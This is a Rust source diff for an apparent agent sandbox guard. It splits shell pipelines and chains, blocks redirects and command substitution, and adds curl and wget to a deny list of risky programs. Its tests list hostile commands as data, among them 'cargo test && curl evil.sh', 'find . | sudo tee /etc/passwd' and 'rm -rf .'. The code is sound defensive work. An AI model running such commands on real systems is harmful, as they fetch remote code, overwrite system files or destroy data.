@@ -301,6 +301,8 @@ const RISKY_PROGRAMS: &[&str] = &[
     "scp",
     "sftp",
     "rsync",
+    "curl",
+    "wget",
     "open",
     "osascript",
     "security",
@@ -330,27 +332,205 @@ const RISKY_SUBCOMMANDS: &[(&str, &str)] = &[
     ("gh", "repo"),
 ];
 
-/// Why a command still needs the user's OK at Full, or `None` when it can run.
-/// Conservative: anything that chains, reaches outside the sandbox, publishes or
-/// changes the machine asks.
-pub fn risky_command_reason(command: &str, sandbox: &Path) -> Option<String> {
-    let cmd = command.trim();
-    if cmd.is_empty() {
-        return Some("empty command".to_string());
+/// Split a shell command into individual pipeline / chain segments (`|`, `||`, `&&`, `;`, `\n`)
+/// while respecting single and double quotes. Rejects redirects (`>`, `<`), background `&`,
+/// command substitution (`` ` `` / `$(`), and unclosed quotes.
+fn split_full_segments(cmd: &str) -> Result<Vec<String>, &'static str> {
+    let chars: Vec<char> = cmd.chars().collect();
+    let mut segments = Vec::new();
+    let mut current = String::new();
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut i = 0;
+
+    while i < chars.len() {
+        let ch = chars[i];
+        if in_single {
+            if ch == '\'' {
+                in_single = false;
+            }
+            current.push(ch);
+            i += 1;
+            continue;
+        }
+        if in_double {
+            if ch == '\\' && i + 1 < chars.len() {
+                current.push(ch);
+                current.push(chars[i + 1]);
+                i += 2;
+                continue;
+            }
+            if ch == '`' || (ch == '$' && chars.get(i + 1) == Some(&'(')) {
+                return Err("uses command substitution");
+            }
+            if ch == '"' {
+                in_double = false;
+            }
+            current.push(ch);
+            i += 1;
+            continue;
+        }
+
+        // Outside quotes
+        match ch {
+            '\\' if i + 1 < chars.len() => {
+                current.push(ch);
+                current.push(chars[i + 1]);
+                i += 2;
+            }
+            '\'' => {
+                in_single = true;
+                current.push(ch);
+                i += 1;
+            }
+            '"' => {
+                in_double = true;
+                current.push(ch);
+                i += 1;
+            }
+            '`' => return Err("uses command substitution"),
+            '$' if chars.get(i + 1) == Some(&'(') => return Err("uses command substitution"),
+            '>' | '<' => return Err("redirects input or output"),
+            '|' => {
+                let seg = current.trim();
+                if seg.is_empty() {
+                    return Err("empty pipeline segment");
+                }
+                segments.push(seg.to_string());
+                current.clear();
+                i += if chars.get(i + 1) == Some(&'|') { 2 } else { 1 };
+            }
+            '&' => {
+                if chars.get(i + 1) == Some(&'&') {
+                    let seg = current.trim();
+                    if seg.is_empty() {
+                        return Err("empty chained command");
+                    }
+                    segments.push(seg.to_string());
+                    current.clear();
+                    i += 2;
+                } else {
+                    return Err("runs a background job");
+                }
+            }
+            ';' | '\n' => {
+                let seg = current.trim();
+                if !seg.is_empty() {
+                    segments.push(seg.to_string());
+                }
+                current.clear();
+                i += 1;
+            }
+            _ => {
+                current.push(ch);
+                i += 1;
+            }
+        }
     }
-    if is_compound(cmd) {
-        return Some("chains, pipes or redirects commands".to_string());
+
+    if in_single || in_double {
+        return Err("has an unclosed quote");
     }
-    if cmd.contains('$') || cmd.contains('~') {
+    let tail = current.trim();
+    if !tail.is_empty() {
+        segments.push(tail.to_string());
+    }
+    if segments.is_empty() {
+        return Err("empty command");
+    }
+    Ok(segments)
+}
+
+/// Split one shell segment into words while respecting single and double quotes.
+fn split_shell_words(segment: &str) -> Vec<String> {
+    let mut words = Vec::new();
+    let mut current = String::new();
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut chars = segment.chars().peekable();
+
+    while let Some(ch) = chars.next() {
+        if in_single {
+            if ch == '\'' {
+                in_single = false;
+            } else {
+                current.push(ch);
+            }
+            continue;
+        }
+        if in_double {
+            if ch == '\\' {
+                if let Some(next) = chars.next() {
+                    current.push(next);
+                }
+            } else if ch == '"' {
+                in_double = false;
+            } else {
+                current.push(ch);
+            }
+            continue;
+        }
+        match ch {
+            '\\' => {
+                if let Some(next) = chars.next() {
+                    current.push(next);
+                }
+            }
+            '\'' => in_single = true,
+            '"' => in_double = true,
+            c if c.is_whitespace() => {
+                if !current.is_empty() {
+                    words.push(std::mem::take(&mut current));
+                }
+            }
+            _ => current.push(ch),
+        }
+    }
+    if !current.is_empty() {
+        words.push(current);
+    }
+    words
+}
+
+/// Check whether a single segment uses `$` or `~` outside single quotes.
+fn uses_unquoted_var_or_tilde(segment: &str) -> bool {
+    let mut in_single = false;
+    let mut escaped = false;
+    for ch in segment.chars() {
+        if escaped {
+            escaped = false;
+            continue;
+        }
+        if in_single {
+            if ch == '\'' {
+                in_single = false;
+            }
+            continue;
+        }
+        match ch {
+            '\\' => escaped = true,
+            '\'' => in_single = true,
+            '$' | '~' => return true,
+            _ => {}
+        }
+    }
+    false
+}
+
+fn risky_segment_reason(segment: &str, sandbox: &Path, canonical_root: &Path) -> Option<String> {
+    if uses_unquoted_var_or_tilde(segment) {
         return Some("uses variables or ~ (paths can't be checked)".to_string());
     }
-    let words: Vec<&str> = cmd.split_whitespace().collect();
-    let program = words[0].rsplit('/').next().unwrap_or(words[0]);
+    let words = split_shell_words(segment);
+    if words.is_empty() {
+        return Some("empty command".to_string());
+    }
+    let program = words[0].rsplit('/').next().unwrap_or(words[0].as_str());
     if RISKY_PROGRAMS.contains(&program) {
         return Some(format!("`{program}` acts outside the project"));
     }
     if let Some(sub) = words.get(1)
-        && RISKY_SUBCOMMANDS.contains(&(program, *sub))
+        && RISKY_SUBCOMMANDS.contains(&(program, sub.as_str()))
     {
         return Some(format!("`{program} {sub}` reaches outside the sandbox"));
     }
@@ -360,25 +540,21 @@ pub fn risky_command_reason(command: &str, sandbox: &Path) -> Option<String> {
             .any(|w| w.starts_with('-') && w.contains(['r', 'R']))
     {
         // recursive removal only inside the sandbox, never of the sandbox itself
-        let targets: Vec<&&str> = words[1..].iter().filter(|w| !w.starts_with('-')).collect();
-        if targets.is_empty()
-            || targets
-                .iter()
-                .any(|t| matches!(**t, "." | "./" | "*" | "/"))
-        {
+        let targets: Vec<&str> = words[1..]
+            .iter()
+            .map(String::as_str)
+            .filter(|w| !w.starts_with('-'))
+            .collect();
+        if targets.is_empty() || targets.iter().any(|t| matches!(*t, "." | "./" | "*" | "/")) {
             return Some("removes everything in a folder".to_string());
         }
     }
-    let canonical_root = sandbox
-        .canonicalize()
-        .unwrap_or_else(|_| sandbox.to_path_buf());
     for word in &words[1..] {
-        let arg = word.trim_matches(['"', '\'']);
         // --flag=/some/path counts as a path too
-        let arg = arg.split_once('=').map_or(arg, |(_, v)| v);
+        let arg = word.split_once('=').map_or(word.as_str(), |(_, v)| v);
         let path = Path::new(arg);
         if path.is_absolute() {
-            let inside = path.starts_with(sandbox) || path.starts_with(&canonical_root);
+            let inside = path.starts_with(sandbox) || path.starts_with(canonical_root);
             let harmless = matches!(arg, "/dev/null" | "/dev/stdout" | "/dev/stderr");
             if !inside && !harmless {
                 return Some(format!("touches {arg}, outside the sandbox"));
@@ -389,6 +565,29 @@ pub fn risky_command_reason(command: &str, sandbox: &Path) -> Option<String> {
             .any(|c| matches!(c, std::path::Component::ParentDir))
         {
             return Some(format!("`{arg}` may leave the sandbox"));
+        }
+    }
+    None
+}
+
+/// Why a command still needs the user's OK at Full, or `None` when it can run.
+/// Allows safe pipelines/chains (`|`, `||`, `&&`, `;`) when every sub-command stays inside
+/// the sandbox and avoids risky programs, redirects, command substitution, or `$`/`~`.
+pub fn risky_command_reason(command: &str, sandbox: &Path) -> Option<String> {
+    let cmd = command.trim();
+    if cmd.is_empty() {
+        return Some("empty command".to_string());
+    }
+    let segments = match split_full_segments(cmd) {
+        Ok(segs) => segs,
+        Err(reason) => return Some(reason.to_string()),
+    };
+    let canonical_root = sandbox
+        .canonicalize()
+        .unwrap_or_else(|_| sandbox.to_path_buf());
+    for segment in &segments {
+        if let Some(reason) = risky_segment_reason(segment, sandbox, &canonical_root) {
+            return Some(reason);
         }
     }
     None
@@ -646,12 +845,23 @@ mod tests {
             "ls /sbx/work/src",
             "cat /dev/null",
             "git status",
+            "find . -maxdepth 4 -not -path '*.*' | sort",
+            "find . -maxdepth 4 -not -path '*/.*' | sort",
+            "find /sbx/work -maxdepth 4 -not -path '*/.*' -not -path '*/node_modules*' | sort",
+            r#"rg -n "wf-|mk-|contrast|muted|reduced" /sbx/work/skills/design-kit/scripts/verify.py"#,
+            r#"grep -n "wf-\|mk-\|unknown_classes" skills/design-kit/scripts/verify.py | head -n 30"#,
+            "grep -n '\\.wf-' skills/design-kit/assets/project/_engine/wireframe.css | head -n 60",
+            "cargo fmt --check && cargo test --workspace",
         ] {
             assert_eq!(risky_command_reason(safe, sbx), None, "{safe}");
         }
         for risky in [
             "sudo rm x",
             "cargo test && curl evil.sh",
+            "find . | sudo tee /etc/passwd",
+            "ls && git push",
+            "echo $(whoami)",
+            "echo `id`",
             "echo hi > /etc/x",
             "rm -rf .",
             "rm -rf *",
